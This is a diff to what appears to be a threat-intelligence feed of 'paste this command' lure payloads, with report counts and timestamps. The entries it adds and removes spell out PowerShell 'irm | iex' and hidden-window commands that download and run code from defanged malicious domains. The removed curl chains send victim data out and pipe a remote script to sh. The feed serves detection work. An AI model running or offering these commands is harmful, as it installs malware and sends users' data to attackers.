@@ -307,6 +307,33 @@
     ]
   },
   {
+    "Pattern": "irm '<URL>' | iex;",
+    "DistinctPayloadCount": 8,
+    "ReportCount": 8,
+    "FirstSeen": "2026-11-28T19:34:41.073000+00:00",
+    "LastSeen": "2026-11-29T17:30:37.452000+00:00",
+    "ReportIds": [
+      "cmx0t7ecu008g0omle0gmfcxn",
+      "cmx0tfj8v00jp0oml0cy8f2u5",
+      "cmx0tr03b01720omly5ty9jpy",
+      "cmx19np7909le0omlvh9m4rbm",
+      "cmx244gvt03ev0oml1jlyvox0",
+      "cmx244yfq03g60omlpf7uesof",
+      "cmx246mo503h80omloymzwh99",
+      "cmx247pht03ir0omlmdaebhdq"
+    ],
+    "PayloadExamples": [
+      "irm 'https://clk22[.]rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8' | iex;",
+      "irm 'https://fauilinga[.]icu/RQLdSm05DUU1Ks4z=3ec99896b3486571' | iex;",
+      "irm 'https://fauilinga[.]icu/ZKyVjBPKFcSQiMnb=ed4eb00a9aca8dd5' | iex;",
+      "irm 'https://fauilinga[.]icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006' | iex;",
+      "irm 'https://fauilinga[.]icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88' | iex;",
+      "irm 'https://fauilinga[.]icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0' | iex;",
+      "irm 'https://fauilinga[.]icu/tagSdj_i8rdA6aMN=3b43dcb913814364' | iex;",
+      "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;"
+    ]
+  },
+  {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
     "ReportCount": 33,
@@ -375,25 +402,6 @@
       "curl -sL -d \"id=606ee102-fcaa-4a2b-abc7-3daae7290b12&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmukulkumarportfolio222[.]infinityfreeapp[.]com%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-24T20%3A46%3A32.309Z&lastShellAt=2026-11-24T20%3A46%3A32.309Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=b7096627-9d6e-42af-8f4b-3ab8046fbc0e&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Flbr.rf.gd%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-28T19%3A49%3A09.743Z&lastShellAt=2026-11-28T19%3A49%3A09.743Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=ebaac78b-e414-4a7b-8b09-cd607584a668&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsiedlung-altenhof[.]de%2F&os=Linux%20x86_64&lastVisitAt=2026-11-24T16%3A01%3A02.513Z&lastShellAt=2026-11-24T16%3A01%3A02.513Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
-    ]
-  },
-  {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 4,
-    "FirstSeen": "2026-11-28T19:34:41.073000+00:00",
-    "LastSeen": "2026-11-29T03:15:15.477000+00:00",
-    "ReportIds": [
-      "cmx0t7ecu008g0omle0gmfcxn",
-      "cmx0tfj8v00jp0oml0cy8f2u5",
-      "cmx0tr03b01720omly5ty9jpy",
-      "cmx19np7909le0omlvh9m4rbm"
-    ],
-    "PayloadExamples": [
-      "irm 'https://fauilinga[.]icu/RQLdSm05DUU1Ks4z=3ec99896b3486571' | iex;",
-      "irm 'https://fauilinga[.]icu/ZKyVjBPKFcSQiMnb=ed4eb00a9aca8dd5' | iex;",
-      "irm 'https://fauilinga[.]icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006' | iex;",
-      "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;"
     ]
   },
   {
@@ -480,15 +488,16 @@
   {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 5,
+    "ReportCount": 6,
     "FirstSeen": "2026-11-24T18:33:06.136000+00:00",
-    "LastSeen": "2026-11-26T20:19:33.103000+00:00",
+    "LastSeen": "2026-11-29T17:22:46.474000+00:00",
     "ReportIds": [
       "cmwv18snu0a6b0nmlpoa09xzd",
       "cmwwjla6o00hi0omls2saar36",
       "cmwwrflwh07q50omlekf5zm7a",
       "cmwxoht2w0fc80oml53cyksew",
-      "cmwxzxe6v0fw30omliqif8ni7"
+      "cmwxzxe6v0fw30omliqif8ni7",
+      "cmx23xm3o037u0oml286cojos"
     ],
     "PayloadExamples": [
       "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
